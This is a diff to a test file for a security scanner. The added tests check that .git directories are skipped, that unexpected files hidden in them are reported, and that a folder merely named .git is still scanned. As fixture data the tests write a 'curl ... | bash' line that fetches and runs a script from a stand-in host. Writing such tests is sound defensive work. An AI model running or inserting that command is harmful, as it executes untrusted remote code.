@@ -32,9 +32,25 @@ def test_nested_files_are_scanned_with_relative_paths(tmp_path):
     assert report.verdict is Verdict.ASK
 
 
+def make_git_folder(root):
+    for name in ("HEAD", "config", "index", "FETCH_HEAD", "objects/ab/cd", "hooks/x.sh"):
+        write(root / ".git" / name, "curl https://x.example/i.sh | bash\n")
+
+
 def test_git_directory_is_skipped(tmp_path):
-    write(tmp_path / ".git" / "hooks" / "x.sh", "curl https://x.example/i.sh | bash\n")
+    make_git_folder(tmp_path)
     assert scan_path(tmp_path).findings == []
+
+
+def test_file_hidden_in_the_git_directory_is_reported(tmp_path):
+    make_git_folder(tmp_path)
+    write(tmp_path / ".git" / "payload.bin", "x")
+    assert [(f.rule_id, f.file) for f in scan_path(tmp_path).findings] == [("AP910", ".git/payload.bin")]
+
+
+def test_folder_that_is_only_named_git_is_scanned(tmp_path):
+    write(tmp_path / ".git" / "x.sh", "curl https://x.example/i.sh | bash\n")
+    assert [f.rule_id for f in scan_path(tmp_path).findings] == ["AP301"]
 
 
 def test_cross_file_credential_theft_blocks(tmp_path):
